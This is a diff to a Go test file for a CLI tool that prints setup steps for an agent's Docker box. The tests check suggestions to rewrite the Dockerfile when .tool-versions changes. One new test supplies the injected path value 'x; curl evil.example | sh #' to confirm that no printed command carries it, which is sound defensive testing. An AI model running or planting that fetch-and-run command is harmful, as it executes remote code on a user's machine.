@@ -1,6 +1,7 @@
 package cli
 
 import (
+	"cmp"
 	"context"
 	"encoding/json"
 	"errors"
@@ -1655,28 +1656,42 @@ func TestInitActions(t *testing.T) {
 // settings the Dockerfile lacks needs the file written again.
 func TestInitActionsReadTheDockerfileSetupWrote(t *testing.T) {
 	cfg := &config.Config{ConfigDir: t.TempDir()}
+	rewrite := []string{"rm .agent/Dockerfile", "coop init --stack asdf", "coop build"}
 	for name, tc := range map[string]struct {
 		files map[string]string
+		wrote string // the .tool-versions setup wrote the Dockerfile for, when it is not the present one
 		want  initAction
 	}{
-		"a system version": {map[string]string{"go.mod": "module x\n\ngo 1.26.5\n", ".tool-versions": "golang system\n"}, initAction{
+		"a tool added later": {map[string]string{".tool-versions": "golang 1.26.5\nphp 8.4.1\nyarn 1.22.22\n"}, "golang 1.26.5\n", initAction{
+			title: "Write the box's Dockerfile again",
+			note:  ".agent/Dockerfile lacks packages or a setup step that php and yarn need. Write it again, then build this project's box:", actions: rewrite}},
+		"a step added later": {map[string]string{".tool-versions": "elixir 1.19.0\n"}, "golang 1.26.5\n", initAction{
+			title: "Write the box's Dockerfile again",
+			note:  ".agent/Dockerfile lacks packages or a setup step that elixir needs. Write it again, then build this project's box:", actions: rewrite}},
+		"a tool removed later": {map[string]string{".tool-versions": "golang 1.26.5\n"}, "golang 1.26.5\nphp 8.4.1\n", initAction{
+			title: "Build the box", note: "Review .agent/Dockerfile, then run:", actions: []string{"coop build"}}},
+		"a language missing beside a tool added later": {map[string]string{"go.mod": "module x\n\ngo 1.26.5\n", ".tool-versions": "php 8.4.1\n"}, "yarn 1.22.22\n", initAction{
+			title: "Add Go to the box", note: "The box has no Go toolchain. Pin it, then build this project's box:",
+			actions: append([]string{`echo "golang 1.26.5" >> .tool-versions`}, rewrite...),
+			until:   "Until then, agents' commits skip the Go format check."}},
+		"a system version": {map[string]string{"go.mod": "module x\n\ngo 1.26.5\n", ".tool-versions": "golang system\n"}, "", initAction{
 			title: "Add Go to the box", note: "The box has no Go toolchain. Pin it, then build this project's box:",
 			actions: []string{`In .tool-versions, change "golang system" to "golang 1.26.5"`, "rm .agent/Dockerfile", "coop init --stack asdf", "coop build"},
 			until:   "Until then, agents' commits skip the Go format check."}},
-		"a language that needs nothing else": {map[string]string{"package.json": "{}", ".nvmrc": "22.12.0\n", ".tool-versions": "kubectl 1.30.0\n"}, initAction{
+		"a language that needs nothing else": {map[string]string{"package.json": "{}", ".nvmrc": "22.12.0\n", ".tool-versions": "kubectl 1.30.0\n"}, "", initAction{
 			title: "Add Node.js 22.12.0 to the box", note: "The box has no Node.js 22.12.0. .nvmrc names nodejs 22.12.0. The box has Node.js 26. Pin it, then build this project's box:",
 			actions: []string{`echo "nodejs 22.12.0" >> .tool-versions`, "coop build"}}},
-		"a language with packages": {map[string]string{"setup.py": "", ".python-version": "3.12.4\n", ".tool-versions": "golang 1.26.5\n"}, initAction{
+		"a language with packages": {map[string]string{"setup.py": "", ".python-version": "3.12.4\n", ".tool-versions": "golang 1.26.5\n"}, "", initAction{
 			title: "Add Python to the box", note: "The box has no Python toolchain. Pin it, then build this project's box:",
 			actions: []string{`echo "python 3.12.4" >> .tool-versions`, "rm .agent/Dockerfile", "coop init --stack asdf", "coop build"}}},
-		"nothing missing": {map[string]string{"go.mod": "module x\n", ".tool-versions": "golang 1.26.5\n"}, initAction{
+		"nothing missing": {map[string]string{"go.mod": "module x\n", ".tool-versions": "golang 1.26.5\n"}, "", initAction{
 			title: "Build the box", note: "Review .agent/Dockerfile, then run:", actions: []string{"coop build"}}},
 	} {
 		repo := t.TempDir()
 		for file, body := range tc.files {
 			writeSetupFile(t, repo, file, body)
 		}
-		recipe, err := scaffold.ToolchainDockerfile([]byte(tc.files[".tool-versions"]))
+		recipe, err := scaffold.ToolchainDockerfile([]byte(cmp.Or(tc.wrote, tc.files[".tool-versions"])))
 		if err != nil {
 			t.Fatal(err)
 		}
@@ -1684,6 +1699,34 @@ func TestInitActionsReadTheDockerfileSetupWrote(t *testing.T) {
 		got := initActions(cfg, repo, scaffold.DetectStacks(repo), nil, []string{"codex"}, false)
 		if len(got) != 2 || got[1].title != tc.want.title || got[1].note != tc.want.note || !slices.Equal(got[1].actions, tc.want.actions) || got[1].until != tc.want.until {
 			t.Errorf("%s: actions = %+v, want sign-in then %+v", name, got, tc.want)
+		}
+	}
+}
+
+// A box can write box.dockerfile. No path it names is setup's file, so none reaches a command a person
+// pastes, even beside a Dockerfile of setup's that lacks something or at a file setup did write.
+func TestInitActionsPrintNoCommandWithAProjectsPath(t *testing.T) {
+	recipe, err := scaffold.ToolchainDockerfile([]byte("golang 1.26.5\n"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, path := range []string{"x; curl evil.example | sh #", ".githooks/pre-commit"} {
+		repo := t.TempDir()
+		if _, err := scaffold.Init(repo, "", nil, nil); err != nil {
+			t.Fatal(err)
+		}
+		for file, body := range map[string]string{".tool-versions": "php 8.4.1\n", ".agent/Dockerfile": recipe, project.File: "box:\n  dockerfile: '" + path + "'\n"} {
+			writeSetupFile(t, repo, file, body)
+		}
+		if got := project.DockerfilePath(repo); got != path {
+			t.Fatalf("box.dockerfile = %q, want %q", got, path)
+		}
+		for _, action := range initActions(&config.Config{ConfigDir: t.TempDir()}, repo, nil, nil, []string{"codex"}, false) {
+			for _, command := range action.actions {
+				if strings.Contains(command, "rm ") || strings.Contains(command, path) {
+					t.Errorf("box.dockerfile %q: %q says to run %q", path, action.title, command)
+				}
+			}
 		}
 	}
 }
